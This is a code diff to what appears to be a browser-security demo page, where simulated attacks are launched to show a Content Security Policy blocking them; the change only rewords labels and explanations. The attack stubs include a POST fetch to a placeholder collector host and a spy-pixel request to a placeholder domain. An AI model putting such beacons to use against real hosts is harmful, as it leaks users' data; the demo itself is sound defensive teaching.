@@ -22,8 +22,8 @@ const demo = window.trustedTypes?.createPolicy('attack-demo', {
 
 const attacks = {
   stranger: {
-    name: "Load a stranger's script",
-    why: 'Scripts may only come from sources I approved.',
+    name: 'Load external script',
+    why: 'Only same-origin scripts may load.',
     throwIt: () => launch('crate'),
     attempt() {
       const script = document.createElement('script');
@@ -33,16 +33,16 @@ const attacks = {
     },
   },
   send: {
-    name: 'Send data to a stranger',
-    why: 'The page may not talk to servers I did not approve.',
+    name: 'Send data out',
+    why: 'Outbound requests are blocked.',
     throwIt: () => launch('bottle'),
     attempt() {
       fetch('https://collector.invalid/', { method: 'POST', body: 'hello' }).catch(() => {});
     },
   },
   inject: {
-    name: 'Inject some code',
-    why: 'Code written straight into the page never runs.',
+    name: 'Inject inline code',
+    why: 'Inline scripts never run.',
     throwIt: () => launch('coconut'),
     attempt() {
       const script = document.createElement('script');
@@ -53,7 +53,7 @@ const attacks = {
   },
   pixel: {
     name: 'Plant a spy pixel',
-    why: 'Images may only come from this site.',
+    why: 'Only same-origin images may load.',
     throwIt: () => launch('gull'),
     attempt() {
       new Image().src = 'https://spy.invalid/pixel.gif';
@@ -61,7 +61,7 @@ const attacks = {
   },
   domxss: {
     name: 'Inject raw HTML',
-    why: 'Untrusted strings cannot write to DOM HTML sinks.',
+    why: 'Raw strings cannot write to DOM sinks.',
     throwIt: () => launch('anchor'),
     attempt() {
       if (!window.trustedTypes) {
